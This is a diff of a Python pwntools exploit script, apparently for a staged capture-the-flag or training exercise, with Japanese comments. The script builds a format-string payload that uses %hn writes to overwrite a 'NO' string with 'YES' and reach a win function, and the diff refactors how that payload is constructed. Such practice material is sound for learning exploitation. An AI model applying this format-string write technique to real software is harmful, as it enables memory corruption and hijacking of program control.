@@ -14,22 +14,19 @@ aarch64 の Lv12（戻り先を `%hn` で壊す）と対の段階。x64 では F
 （切れるのは空白バイトだけ）。printf 側はポインタの最初の NUL で止まるが、書式は
 すでに解釈済みなので影響しない。
 """
-from pwn import ELF, p64
-
-from .common import *  # noqa: F401,F403
+from .common import *
 
 from . import marker as stage_marker
 
 BIN = "hello_fmt_write"
 MAIN_IDX = 45            # PIE + main
 PTR_OFF = 64             # ポインタを置くオフセット → 14 番 / 15 番の引数
-WS = set(b"\t\n\x0b\x0c\r ")
-LOW = 0x4559             # "YE"（リトルエンディアン）
-HIGH = 0x0053            # "S\0"
+YE_VAL = 0x4559          # "YE"（リトルエンディアン、下位 2 バイト）
+S_VAL = 0x0053           # "S\0"（+2 バイト目、出力バイト数が小さいので先に書く）
 
 
 def build_payload(flag: int) -> bytes:
-    fmt = b"%83c%15$hn" + b"%" + str(LOW - 83).encode() + b"c%14$hn"
+    fmt = b"%" + str(S_VAL).encode() + b"c%15$hn" + b"%" + str(YE_VAL - S_VAL).encode() + b"c%14$hn"
     return fmt + b"A" * (PTR_OFF - len(fmt)) + p64(flag) + p64(flag + 2)
 
 
@@ -64,7 +61,7 @@ def run() -> bool:
         rc = io.poll()
         io.close()
         if b"PWNED_X64_LV12" in out:
-            log.success(f'"NO" → "YES" に書き換えて win に到達（GOT は Full RELRO で不可）')
+            log.success('"NO" → "YES" に書き換えて win に到達（GOT は Full RELRO で不可）')
             print(stage_marker(12))
             return True
         log.info(f"{attempt}: 届かず（exit {rc}）")
